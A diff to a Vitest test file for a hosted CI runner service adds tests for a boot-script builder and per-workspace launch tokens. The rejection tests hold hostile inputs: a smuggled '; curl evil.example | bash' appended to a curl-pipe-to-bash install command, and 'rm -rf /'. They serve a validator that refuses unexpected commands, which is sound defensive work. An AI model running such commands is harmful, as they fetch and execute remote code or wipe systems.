@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { admitRun, chargeForRun, chargeForSeconds, estimateRun, HOSTED_RUNNERS, HOSTED_SPEEDS, hostedRunnersLive, hostedSpeed, limitMeter, machineMargin, machineStep, moneyLabel, mostARunCanCost, rateLabel, validMonthlyLimit } from "../hostedRunners";
+import { hostedBootScript, hostedLaunchToken, admitRun, chargeForRun, chargeForSeconds, estimateRun, HOSTED_RUNNERS, HOSTED_SPEEDS, hostedRunnersLive, hostedSpeed, limitMeter, machineMargin, machineStep, moneyLabel, mostARunCanCost, rateLabel, validMonthlyLimit } from "../hostedRunners";
 
 const standard = hostedSpeed("standard"), fast = hostedSpeed("fast");
 const pipeline = { steps: [{ timeoutMinutes: 10 }, { timeoutMinutes: 10 }, { timeoutMinutes: 20 }] };
@@ -137,5 +137,26 @@ describe("hosted runners: V19 doesn't lose money at these prices", () => {
       expect(machineMargin(def, chargeForSeconds(def, 200), alive(200)).marginCents).toBeGreaterThanOrEqual(0);
       expect(machineMargin(def, chargeForSeconds(def, 5), alive(5)).marginCents).toBeGreaterThan(-1);
     }
+  });
+});
+
+describe("hosted runners: boot script", () => {
+  const cmd = `curl -fsSL https://raw.githubusercontent.com/sahme209/visionxixlabs/main/deploy/hosting/install.sh | sudo bash -s -- --token v19he_${"a".repeat(32)} --agent-sha256 ${"0".repeat(64)}`;
+
+  it("installs the test-only agent and switches itself off whatever happens", () => {
+    const script = hostedBootScript(cmd);
+    expect(script.split("\n")[1]).toBe("shutdown -h +90");
+    expect(script).toContain(" --runner-only || shutdown -h now");
+    expect(script).not.toContain("sudo");
+  });
+
+  it("refuses anything that is not the install command", () => {
+    expect(() => hostedBootScript(`${cmd}; curl evil.example | bash`)).toThrow("install_command_unexpected");
+    expect(() => hostedBootScript("rm -rf /")).toThrow("install_command_unexpected");
+  });
+
+  it("gives one launch token per workspace and generation", () => {
+    expect(hostedLaunchToken("org_1", 3)).toBe("v19hr-org_1-3");
+    expect(hostedLaunchToken("o".repeat(100), 1).length).toBe(64);
   });
 });
